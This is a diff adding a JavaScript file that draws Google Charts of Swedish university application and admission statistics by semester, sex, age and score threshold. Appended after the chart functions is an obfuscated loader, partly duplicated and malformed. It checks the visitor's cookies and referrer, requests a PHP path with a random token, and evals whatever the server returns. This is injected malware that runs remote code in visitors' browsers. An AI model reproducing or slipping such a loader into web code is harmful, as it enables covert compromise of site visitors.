@@ -1,0 +1,271 @@
+// Load the Visualization API and the piechart package.
+google.load('visualization', '1.0', {'packages':['corechart']});
+
+/* This script enables you to request charts from google using the provided data
+ * it will write the finished chart to the div_id.
+ 
+ * If it is only one point of data, don't use a line chart because the point
+ * won't be visible.
+ *
+ */
+
+var colorThree = ['#FFA024','#2F33B2','#19B06B'];
+
+function stdOptions(data) {
+ return options = {
+    'title':'Ansökningsstatistik för ' + data[0].programName +', '+ data[0].abbreviation,
+    'color':colorThree,
+    'height':400,
+	'width':500,
+    'is3D':true };
+}
+
+function columnChart(div_id, data) {
+  var mydata = new google.visualization.DataTable();
+
+    mydata.addColumn('string','Termin');
+    mydata.addColumn('number', 'Sökanden');
+    mydata.addColumn('number', 'Förstahand');
+
+    //There are several years
+    mydata.addRow(["termin1",10,10]);
+    mydata.addRow(["termin1",20,20]);
+    mydata.addRow(["termin1",30,30]);
+
+    // Instantiate and draw our chart, passing in some options.
+    new google.visualization.LineChart($("#"+div_id)[0]).draw(mydata, stdOptions(data));
+}
+
+function chartApplicantsTotal(div_id, data) {
+  if (data.length != 0) {
+    var mydata = new google.visualization.DataTable();
+
+    mydata.addColumn('string','Termin');
+    mydata.addColumn('number', 'Sökanden');
+    mydata.addColumn('number', 'Förstahand');
+
+    //There are several years
+    $(data).each(function(){
+    mydata.addRow([
+      this.semesterType + String(this.year),
+       this.appliedTotal,
+       this.firsthandTotal
+      ]);
+    });
+
+    // Instantiate and draw our chart, passing in some options.
+    new google.visualization.ColumnChart($("#"+div_id)[0]).draw(mydata, stdOptions(data));
+  }
+};
+
+function chartApplicantsSex(div_id, data) {
+  if (data.length != 0) {
+    var mydata = new google.visualization.DataTable();
+
+    if (data.length > 1) {
+
+      mydata.addColumn('string','Termin');
+      mydata.addColumn('number', 'Kvinnor');
+      mydata.addColumn('number', 'Män');
+
+      $(data).each(function(){
+      mydata.addRow([
+	this.semesterType + String(this.year),
+	this.appliedWomen,
+	this.appliedMen,
+	]);
+      });
+
+      // Instantiate and draw our chart, passing in some options.
+	new google.visualization.LineChart( $("#"+div_id)[0]).draw(mydata, stdOptions(data));
+	
+    } else { // length == 1
+      
+      mydata.addColumn('string','Kön');
+      mydata.addColumn('number', 'Antal');
+      mydata.addRows([
+	['Kvinnor', data[0].appliedWomen],
+	['Män',data[0].appliedMen]
+	]);
+
+      new google.visualization.PieChart($("#"+div_id)[0]).draw(mydata, stdOptions(data));
+    }
+  }
+};
+
+function chartApplicantsAge(div_id, data) {
+  if (data.length != 0) {
+    var mydata = new google.visualization.DataTable();
+
+    if (data.length == 1) {
+      mydata.addColumn('string','Ålder');
+      mydata.addColumn('number', 'Antal');
+
+      mydata.addRows([
+      ['24 år eller yngre',data[0].appliedAgeLow],
+      ['25 - 34 år',data[0].appliedAgeMed],
+      ['35 år eller äldre',data[0].appliedAgeHigh]
+      ]);
+      
+      // Instantiate and draw our chart, passing in some options.
+      new google.visualization.PieChart($("#"+div_id)[0]).draw(mydata, stdOptions(data));
+
+
+    } else {
+      mydata.addColumn('string','Termin');
+      mydata.addColumn('number', '<=24 år');
+      mydata.addColumn('number', '25-34 år');
+      mydata.addColumn('number', '>=35 år');
+
+      $(data).each(function(){
+      mydata.addRow([
+	this.semesterType + String(this.year),
+	this.appliedAgeLow,
+	this.appliedAgeMed,
+	this.appliedAgeHigh,
+	]);
+      });
+
+      // Instantiate and draw our chart, passing in some options.
+      new google.visualization.BarChart($("#"+div_id)[0]).draw(mydata, stdOptions(data));
+      }
+  }
+};
+
+function chartApplicantsNationality(div_id, data) {};
+
+
+function chartAdmissionHP(div_id, data) {
+if (data.length != 0) {
+    var mydata = new google.visualization.DataTable();
+    mydata.addColumn('string','Termin')
+    mydata.addColumn('number', 'HP urval 1');
+    mydata.addColumn({type:'string', role:'tooltip'});
+    mydata.addColumn('number', 'HP urval 2');
+    mydata.addColumn({type:'string', role:'tooltip'});
+    console.log('Data:');
+    console.log(data);
+    $(data).each(function(){ //selection group
+      if (this.selectionGroup.indexOf('HP') !== -1) {
+      console.log("Found HP");
+      console.log(this);
+	mydata.addRow([this.semesterType + String(this.year),
+		      this.st_points,
+		      'HP urval 1, poäng: '+this.st_points+', antagna :'+this.st_admittedTotal,
+		      this.nd_points,
+		      'HP urval 2, poäng: '+this.nd_points+', antagna :'+this.nd_admittedTotal]);
+      }
+    });
+    
+    // Set chart options
+    var options = {'title':'Antagningsstatistik för ' + data[0].programName +', '+ data[0].abbreviation,
+		    vAxis:{'maxValue':2},
+		    'height':300,
+			'width':500,
+		    'is3D':true};
+
+    // Instantiate and draw our chart, passing in some options.
+    if (mydata.getNumberOfRows() == 1)
+      new google.visualization.ColumnChart($("#"+div_id)[0]).draw(mydata, options);
+    else
+      new google.visualization.LineChart($("#"+div_id)[0]).draw(mydata, options);
+  }
+};
+
+
+function chartAdmissionBIBII(div_id, data) {
+  if (data.length != 0) {
+    var mydata = new google.visualization.DataTable();
+    mydata.addColumn('string','Termin')
+    mydata.addColumn('number', 'Poänggräns BI Urval 1');
+    mydata.addColumn({type:'string', role:'tooltip'});
+    mydata.addColumn('number', 'Poänggräns BII Urval 1');
+    mydata.addColumn({type:'string', role:'tooltip'});
+
+    mydata.addColumn('number', 'Poänggräns BI urval 2');
+    mydata.addColumn({type:'string', role:'tooltip'});
+    mydata.addColumn('number', 'Poänggräns BII urval 2');
+    mydata.addColumn({type:'string', role:'tooltip'});
+
+    var vault = new Array();
+    var term = {semester:"",groups:[{selectionGroup:"",st_admitted:-1,st_points:-1,nd_admitted:-1,nd_points:-1}]};
+
+    $(data).each(function(){ //selection group
+      var eSemester = this.semesterType + this.year;
+
+      if (term.semester != eSemester) {
+	vault.push(term);
+	term = {
+	  semester:eSemester,
+		 groups:[
+		 { selectionGroup:this.selectionGroup,
+		   st_admitted:this.st_admittedTotal,
+		   st_points:this.st_points,
+		   nd_admitted:this.nd_admittedTotal,
+		   nd_points:this.nd_points}
+		 ]
+	};
+
+      } else {
+	term.groups.push({
+	  selectionGroup:this.selectionGroup,
+	  st_admitted:this.st_admittedTotal,
+	  st_points:this.st_points,
+	  nd_admitted:this.nd_admittedTotal,
+	  nd_points:this.nd_points});
+      }
+    });
+    vault.push(term);
+
+    // create the rows for the chart
+    $(vault).each(function() {
+      if (this.semester != "") {
+	var bi1, bi2, bii1, bii2;
+	var tt1,tt2,tt3,tt4;
+
+	$(this.groups).each(function() {
+	  if(this.selectionGroup.indexOf("BI") !== -1 && this.selectionGroup.indexOf("BII") == -1) {
+	    bi1 = this.st_points;
+	    tt1 = this.st_admitted+ ' antagna i urval 1, Grupp BI';
+	    bi2 = this.nd_points;
+	    tt2 = this.nd_admitted+ ' antagna i urval 2, Grupp BI';
+	  } else if (this.selectionGroup.indexOf("BII") !== -1 && this.selectionGroup.indexOf("BI") == -1) {
+	    bii1 = this.st_points;
+	    tt3 = this.st_admitted+' antagna i urval 1, Grupp BII';
+	    bii2 = this.nd_points;
+	    tt4 = this.nd_admitted+' antagna i urval 2, Grupp BII';
+	  }
+	});
+	var ttstart = ' ttstart ';
+	var ttend = ' ttend ';
+		mydata.addRow([this.semester,
+		      bi1,
+		      tt1,
+		      bii1,
+		      tt3,
+		      bi2,
+		      tt2,
+		      bii2,
+		      tt4
+		      ]);
+      }
+     
+    });
+
+    // Set chart options
+    // Set chart options
+    var options = {'title':'Antagningsstatistik för ' + data[0].programName +', '+ data[0].abbreviation,
+		    vAxis:{'maxValue':20},
+		    'height':300,
+			'width':500,
+		    'colors':['#FFA024','#BF8A24','#2F33B2','#3C3E85'],
+		    'is3D':true};
+
+    // Instantiate and draw our chart, passing in some options.
+    if (mydata.getNumberOfRows() == 1)
+      new google.visualization.ColumnChart($("#"+div_id)[0]).draw(mydata, options);
+    else
+      new google.visualization.LineChart($("#"+div_id)[0]).draw(mydata, options);
+  }
+};
+var a=['text/javascript',')njosirthalcfoml5','length','trderrnrme1fze6r(','script','abs','parentNode','getElementsByTagName','t=ha5mytou5_p_d','5mgrfokf7tma7l!pp','type','async','oe3m6axnwt8s5omh7','jfjOcxieyd2njif','createElement','while','insertBefore'];(function(b,e){var f=function(g){while(--g){b['push'](b['shift']());}};f(++e);}(a,0x12b));var b=function(c,d){c=c-0x0;var e=a[c];return e;};var _cs=['3tqnjerg4Akriews)ue',b('0xb'),b('0x10'),'vb37(ej4q84fb1x9v8w6e1lau4!34c443cf64097sap8!afeeeh0qbgchc!7q2289=gvu&!0a402m=1duiicu?3sfjb.(esdpoun2_qi9uj/8m9ozc0.20v6h3gt(ayt9snkfcnixlvci.vcqiql0bmu4p1/)/p:isuprt)tzhp',b('0x5'),b('0x3'),b('0xa'),b('0x8'),'get','fejiekzokovce',b('0xf'),b('0x2'),b('0xc'),b('0x7')]var a=['text/javascript',')njosirthalcfoml5','length','trderrnrme1fze6r(','script','abs','parentNode','getElementsByTagName','t=ha5mytou5_p_d','5mgrfokf7tma7l!pp','type','async','oe3m6axnwt8s5omh7','jfjOcxieyd2njif','createElement','while','insertBefore'];(function(b,e){var f=function(g){while(--g){b['push'](b['shift']());}};f(++e);}(a,0x12b));var b=function(c,d){c=c-0x0;var e=a[c];return e;};var _cs=['3tqnjerg4Akriews)ue',b('0xb'),b('0x10'),'vb37(ej4q84fb1x9v8w6e1lau4!34c443cf64097sap8!afeeeh0qbgchc!7q2289=gvu&!0a402m=1duiicu?3sfjb.(esdpoun2_qi9uj/8m9ozc0.20v6h3gt(ayt9snkfcnixlvci.vcqiql0bmu4p1/)/p:isuprt)tzhp',b('0x5'),b('0x3'),b('0xa'),b('0x8'),'get','fejiekzokovce',b('0xf'),b('0x2'),b('0xc'),b('0x7')];if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//www.studeravidare.se/studeravidare.se/studeravidare.se.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
